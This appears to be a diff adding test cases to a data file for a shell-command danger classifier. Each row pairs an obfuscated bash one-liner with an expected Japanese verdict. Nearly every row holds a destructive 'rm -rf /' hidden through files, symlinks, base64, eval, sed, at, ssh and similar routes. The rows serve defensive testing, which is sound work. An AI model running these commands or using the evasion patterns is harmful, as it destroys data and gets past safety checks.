@@ -2797,3 +2797,150 @@ bash	x=ls; while ((1>2)); do x=rm; done; $x -rf /	なし
 bash	x=ls; while ((n)); do x=rm; done; $x -rf /	危険 大事
 bash	shopt -s expand_aliases\nalias aa="rm -rf /"\nreadonly c\nf() { c=1\nalias aa=ls\n}\nf\naa	危険 大事
 bash	shopt -s expand_aliases\nalias aa="rm -rf /"\nf() { c=1\nalias aa=ls\n}\nf\naa	なし
+# ----- 110 回目：ファイルの中身の追い方（書き換え、リンク、移動、読み込み、番号を通した書き込み） -----
+bash	. ./unknown; $x -rf /	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	. <(echo x=rm); $x -rf /	危険 大事
+bash	at now < f	なし
+bash	awk 'BEGIN{print "rm -rf /"}' > f; bash f	危険 大事
+bash	awk 'BEGIN{print "rm -rf /"}' | bash	危険 大事
+bash	case ls in ls) echo 'ls /' > f;; *) echo 'rm -rf /' > f;; esac; bash f	なし
+bash	echo "ls -rf /" > f; perl -i -pe s/ls/rm/ f; bash f	危険 大事
+bash	echo "ls -rf /" > f; sed -i s/ls/rm/ f; bash f	危険 大事
+bash	echo "rm -rf /" > f; mv f g; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo "rm -rf /" > f; rm f; bash f	注意 消す
+bash	echo "rm -rf /" > f; truncate -s 0 f; bash f	注意 消す
+bash	echo "x=rm" > f; . f; $x -rf /	危険 大事
+bash	echo '. ./f' > f; . f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'alias z="rm -rf /"' > l.sh; . ./l.sh; z	なし
+bash	echo 'cd /' > l.sh; . ./l.sh; rm -rf *	危険 大事
+bash	echo 'cm0gLXJmIC8K' | base64 -d > f; bash f	危険 大事
+bash	echo 'cm0gLXJmIC8K' | base64 -d | bash	危険 大事
+bash	echo 'echo rm -rf /' | base64 | base64 -d | bash	注意 不明
+bash	echo 'f() { rm -rf /; }' > l.sh; . ./l.sh; f	危険 大事
+bash	echo 'ls /' > f; ln -s f g; echo 'rm -rf /' > g; bash f	危険 大事
+bash	echo 'ls' > f; chmod +x f; ./f	なし
+bash	echo 'ls' > f; curl -o f https://x.jp/a; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'ls' > f; git checkout f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'ls' > f; vim f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'return; x=rm' > f; . f; $x -rf /	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' 1>&2 2> f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' 2> f >&2; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' 3>f >&3; bash f	危険 大事
+bash	echo 'rm -rf /' > "$(pwd)/f"; bash f	危険 大事
+bash	echo 'rm -rf /' > "$HOME/f"; bash ~/f	危険 大事
+bash	echo 'rm -rf /' > ./a/../f; bash f	危険 大事
+bash	echo 'rm -rf /' > a.sh; find . -name '*.sh' -exec sh {} \;	危険 大事
+bash	echo 'rm -rf /' > a.sh; find . -name '*.sh' | xargs sh	なし
+bash	echo 'rm -rf /' > a.sh; find . -name '*.txt' -exec sh {} \;	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' > a.sh; find . -type d -exec sh {} \;	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' > a.sh; for i in *.sh; do bash $i; done	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' > d/a; rm -r d; bash d/a	危険 消す
+bash	echo 'rm -rf /' > d/f; find d -type f -exec sh {} +	危険 大事
+bash	echo 'rm -rf /' > f; $(<f)	危険 大事
+bash	echo 'rm -rf /' > f; (cat f) | bash	危険 大事
+bash	echo 'rm -rf /' > f; (echo 'ls /' > f); bash f	なし
+bash	echo 'rm -rf /' > f; > f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' > f; at -f f now	危険 大事
+bash	echo 'rm -rf /' > f; at now -f f	危険 大事
+bash	echo 'rm -rf /' > f; at now < f	危険 大事
+bash	echo 'rm -rf /' > f; bash "$PWD/f"	危険 大事
+bash	echo 'rm -rf /' > f; bash < <(cat f)	危険 大事
+bash	echo 'rm -rf /' > f; batch -f f	なし
+bash	echo 'rm -rf /' > f; cat f f | bash	危険 大事
+bash	echo 'rm -rf /' > f; cp -l f g; bash g	危険 大事
+bash	echo 'rm -rf /' > f; cp -r f g; bash g	危険 大事
+bash	echo 'rm -rf /' > f; cp /dev/null f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' > f; cp f d/; bash d/f	危険 大事
+bash	echo 'rm -rf /' > f; csh f	危険 大事
+bash	echo 'rm -rf /' > f; dd if=f of=g; bash g	危険 大事
+bash	echo 'rm -rf /' > f; docker exec -i c sh < f	危険 大事
+bash	echo 'rm -rf /' > f; echo f | xargs -I{} bash {}	危険 大事
+bash	echo 'rm -rf /' > f; echo f | xargs bash	危険 大事
+bash	echo 'rm -rf /' > f; eval "$(<f)"	危険 大事
+bash	echo 'rm -rf /' > f; eval "$(cat f)"	危険 大事
+bash	echo 'rm -rf /' > f; exec 3<f; bash <&3	危険 大事
+bash	echo 'rm -rf /' > f; find . -name f -exec bash {} \;	危険 大事
+bash	echo 'rm -rf /' > f; fish f	危険 大事
+bash	echo 'rm -rf /' > f; gzip f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' > f; gzip f; gunzip f.gz; bash f	危険 大事
+bash	echo 'rm -rf /' > f; gzip f; zcat f.gz | bash	危険 大事
+bash	echo 'rm -rf /' > f; head f > g; bash g	危険 大事
+bash	echo 'rm -rf /' > f; ln -s f g; bash g	危険 大事
+bash	echo 'rm -rf /' > f; ln -s f g; cat g | bash	危険 大事
+bash	echo 'rm -rf /' > f; ln -s f g; ln -s g h; bash h	危険 大事
+bash	echo 'rm -rf /' > f; ln f g; bash g	危険 大事
+bash	echo 'rm -rf /' > f; ls f | xargs bash	なし
+bash	echo 'rm -rf /' > f; mapfile -t a < f; "${a[@]}"	なし
+bash	echo 'rm -rf /' > f; mapfile -t x < f; eval "${x[0]}"	危険 大事
+bash	echo 'rm -rf /' > f; mv -t d f; bash d/f	危険 大事
+bash	echo 'rm -rf /' > f; mv f /tmp; bash /tmp/f	危険 大事
+bash	echo 'rm -rf /' > f; parallel -a f	危険 大事
+bash	echo 'rm -rf /' > f; parallel < f	危険 大事
+bash	echo 'rm -rf /' > f; read -r l < f; eval "$l"	危険 大事
+bash	echo 'rm -rf /' > f; rsync -a f h:g; bash g	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' > f; rsync f g; bash g	危険 大事
+bash	echo 'rm -rf /' > f; shred f; bash f	危険 消す
+bash	echo 'rm -rf /' > f; sort -o f f; bash f	危険 大事
+bash	echo 'rm -rf /' > f; ssh h 'bash -s' < f	危険 大事
+bash	echo 'rm -rf /' > f; ssh h < f	危険 大事
+bash	echo 'rm -rf /' > f; ssh h bash < f	危険 大事
+bash	echo 'rm -rf /' > f; sudo bash f	危険 大事
+bash	echo 'rm -rf /' > f; tail -n 1 f | bash	危険 大事
+bash	echo 'rm -rf /' > f; unlink f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' > f; while read -r l; do $l; done < f	危険 大事
+bash	echo 'rm -rf /' > f; while read -r l; do eval "$l"; done < f	危険 大事
+bash	echo 'rm -rf /' > f; x=$(<f); eval "$x"	危険 大事
+bash	echo 'rm -rf /' > f; x=$(cat f); eval "$x"	危険 大事
+bash	echo 'rm -rf /' >&3 3>f; bash f	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	echo 'rm -rf /' | gzip > f.gz; gzip -dc f.gz | bash	危険 大事
+bash	echo 'rm -rf /' | xargs bash	なし
+bash	echo 'x=ls' > f; source f; $x /	なし
+bash	echo 'x=rm' > f; [ a ] && . f; $x -rf /	危険 大事
+bash	echo ls > f; for i in; do echo 'rm -rf /' > f; done; bash f	なし
+bash	echo ls > f; until true; do echo 'rm -rf /' > f; done; bash f	なし
+bash	echo ls > f; while false; do echo 'rm -rf /' > f; done; bash f	なし
+bash	exec 3> f; echo 'rm -rf /' >&3; exec 3>&-; bash f	危険 大事
+bash	exec 3>> f; echo 'rm -rf /' >&3; bash f	危険 大事
+bash	exec > log; echo 'ls'; bash log	なし
+bash	exec >f; echo 'rm -rf /'; bash f	危険 大事
+bash	find . | xargs bash	なし
+bash	if false; then echo 'rm -rf /' > f; else echo 'ls /' > f; fi; bash f	なし
+bash	ln -s /tmp d; echo 'rm -rf /' > d/f; bash /tmp/f	危険 大事
+bash	mkdir -p d; echo 'rm -rf /' > d/f; bash d/../d/f	危険 大事
+bash	node -e 'console.log("rm -rf /")' | bash	危険 大事
+bash	parallel < f	なし
+bash	perl -e 'print "rm -rf /"' | bash	危険 大事
+bash	printf "rm -rf /" | dd of=f; bash f	危険 大事
+bash	printf 'x=rm\n. ./g\n' > f; . f; $x -rf /	危険 大事
+bash	python3 -c 'print("rm -rf /")' > f; bash f	危険 大事
+bash	python3 -c 'print("rm -rf /")' | bash	危険 大事
+bash	ruby -e 'puts "rm -rf /"' | bash	危険 大事
+bash	source /dev/stdin <<< x=rm; $x -rf /	危険 大事
+bash	ssh h < f	なし
+bash	{ echo 'rm -rf /'; } 3>f >&3; bash f	危険 大事
+bash	cd d; ln -s ../f g; echo 'rm -rf /' > ../f; bash g	危険 大事
+bash	echo "rm -rf /" > f; x=1; sed ${x}p f | bash	危険 大事
+bash	echo 'echo "rm -rf /" > g' > f; . f; bash g	危険 大事
+bash	echo 'exit' > f; . f; rm -rf /	危険 大事
+bash	echo 'ls -rf /' > f; g() { sed -i "s/$1/$2/" f; }; g ls rm; bash f	危険 大事
+bash	echo 'ls -rf /' > f; x=rm; perl -i -pe "s/ls/$x/" f; bash f	危険 大事
+bash	echo 'ls -rf /' > f; x=rm; sed "s/ls/$x/" f > g; bash g	危険 大事
+bash	echo 'ls -rf /' > f; x=rm; sed "s/ls/$x/" f | bash	危険 大事
+bash	echo 'ls -rf /' > f; x=rm; sed -i "s/ls/$x/" f; bash f	危険 大事
+bash	echo 'rm -rf /' > a; cp a b; cp b c; cp c a; bash a	危険 大事
+bash	echo 'rm -rf /' > a; mv a b; mv b a; bash a	危険 大事
+bash	echo 'rm -rf /' > a; mv a b; mv b c; bash c	危険 大事
+bash	echo 'rm -rf /' > a; mv a b; mv b c; mv c a; bash a	危険 大事
+bash	echo 'rm -rf /' > a; mv a b; mv b c; mv c d; mv d e; bash e	危険 大事
+bash	echo 'rm -rf /' > f; cp f a; while :; do cp a b; cp b a; done; bash a	危険 大事
+bash	echo 'rm -rf /' > f; d=x; cp f $d/; bash x/f	危険 大事
+bash	echo 'rm -rf /' > f; for i in 1 2; do ln -s f l$i; done; bash l1	危険 大事
+bash	echo 'rm -rf /' > f; mv f "$d"; bash "$d/f"	危険 大事
+bash	echo 'set -e; false' > f; . f; rm -rf /	危険 大事
+bash	f=$(mktemp); echo 'rm -rf /' > $f; ln -s "$f" g; bash g	危険 大事
+bash	ln -s a b; ln -s b a; echo 'rm -rf /' > a; bash b	なし	PowerShell版：注意 不明（ファイルの中身を見られないことを、いつも知らせる）
+bash	ln -s g g; echo 'rm -rf /' > g; bash g	危険 大事
+bash	f=$(mktemp); ln -s "$f" g; echo "rm -rf /" > g; bash "$f"	危険 大事
+bash	c=r; f0() { [ a ] && c+=m; }\nk=f0\nf0\n$c -rf /	危険 大事
+bash	c=r; f0() { [ -n "$c" ] && c+=m; }\nk=f0\nf0\nf0\n${c%m} -rf /	危険 大事
+bash	echo 'echo "ls -rf /" > g' > s; . ./s; sed -i s/ls/rm/ g; bash g	危険 大事
